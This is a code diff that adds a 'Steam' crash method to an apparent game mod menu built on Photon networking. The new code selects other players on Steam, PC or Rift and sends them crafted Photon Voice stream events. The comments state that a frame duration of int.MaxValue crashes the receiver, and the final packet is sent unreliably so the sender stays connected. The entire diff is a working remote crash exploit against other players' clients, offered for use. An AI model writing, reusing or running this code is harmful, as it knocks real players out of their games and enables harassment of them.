@@ -597,6 +597,101 @@ namespace iiMenu.Modules.Categories
         {
             public static readonly CrashMethod[] Methods =
             {
+                // Steam voice crash. Only ever targets Steam/PC/Rift players; Quest clients are skipped.
+                new CrashMethod("Steam", target =>
+                {
+                    PhotonVoiceNetwork voice = PhotonVoiceNetwork.Instance;
+                    LoadBalancingTransport client = voice?.Client;
+                    if (client == null || client.CurrentRoom == null || PhotonNetwork.CurrentRoom == null)
+                        return false;
+
+                    List<VRRig> rigs = new List<VRRig>();
+
+                    void AddRig(VRRig rig)
+                    {
+                        if (rig == null || rig.IsLocal() || rig.Creator == null)
+                            return;
+
+                        PlatformType platform = rig.GetPlatform();
+                        if (platform != PlatformType.Steam && platform != PlatformType.PC && platform != PlatformType.Rift)
+                            return;
+
+                        if (!rigs.Contains(rig))
+                            rigs.Add(rig);
+                    }
+
+                    void AddActor(int actor)
+                    {
+                        Player player = PhotonNetwork.CurrentRoom.GetPlayer(actor, false);
+                        NetPlayer netPlayer = player == null ? null : PlayerToNetPlayer(player);
+                        if (netPlayer != null)
+                            AddRig(GetVRRigFromPlayer(netPlayer));
+                    }
+
+                    switch (target)
+                    {
+                        case VRRig rig: AddRig(rig); break;
+                        case NetPlayer netPlayer: AddActor(netPlayer.ActorNumber); break;
+                        case Player player: AddActor(player.ActorNumber); break;
+                        case int actor: AddActor(actor); break;
+                        case int[] actors: foreach (int a in actors) AddActor(a); break;
+                        default: foreach (VRRig rig in Players.ActiveRigs) AddRig(rig); break;
+                    }
+
+                    bool sent = false;
+                    foreach (VRRig rig in rigs)
+                    {
+                        int voiceActor = MainToVoiceActor(rig.Creator.ActorNumber);
+                        if (voiceActor <= 0)
+                            continue;
+
+                        int viewId = rig.GetPhotonView()?.ViewID ?? 0;
+                        RaiseEventOptions raise = new RaiseEventOptions { TargetActors = new[] { voiceActor } };
+                        SendOptions send = new SendOptions { Reliability = true, Channel = 0 };
+
+                        client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, new object[] { (byte)0, (byte)2, new byte[] { 0 } }, raise, send);
+
+                        // A normal stream first, so the target has the remote voice set up before the bad info.
+                        client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, new object[]
+                        {
+                            (byte)0,
+                            (byte)1,
+                            new object[]
+                            {
+                                new Dictionary<byte, object>
+                                {
+                                    { 1, (byte)1 }, { 2, 24000 }, { 3, 1 }, { 4, 20000 }, { 5, 30000 }, { 10, viewId }, { 11, (byte)0 }, { 12, Codec.AudioOpus }
+                                }
+                            }
+                        }, raise, send);
+
+                        client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, new object[] { (byte)1, (byte)1, new byte[0], (byte)0 }, raise, send);
+
+                        // Frame duration of int.MaxValue is what crashes the receiver.
+                        client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, new object[]
+                        {
+                            (byte)0,
+                            (byte)1,
+                            new object[]
+                            {
+                                new Dictionary<byte, object>
+                                {
+                                    { 1, (byte)2 }, { 2, 24000 }, { 3, 2 }, { 4, int.MaxValue }, { 5, 30000 }, { 10, viewId }, { 11, (byte)0 }, { 12, Codec.AudioOpus }
+                                }
+                            }
+                        }, raise, send);
+
+                        // Unreliable so an over-limit datagram is dropped instead of disconnecting us.
+                        client.OpRaiseEvent(Photon.Voice.VoiceEvent.Code, new object[] { (byte)2, (byte)1, new byte[1000], (byte)0 }, raise, new SendOptions { Reliability = false, Channel = 0 });
+
+                        sent = true;
+                    }
+
+                    if (sent)
+                        try { client.LoadBalancingPeer.SendOutgoingCommands(); } catch { }
+
+                    return sent;
+                }, minDelay: 0.5f)
             };
 
             private static float _lastMissingWarn;
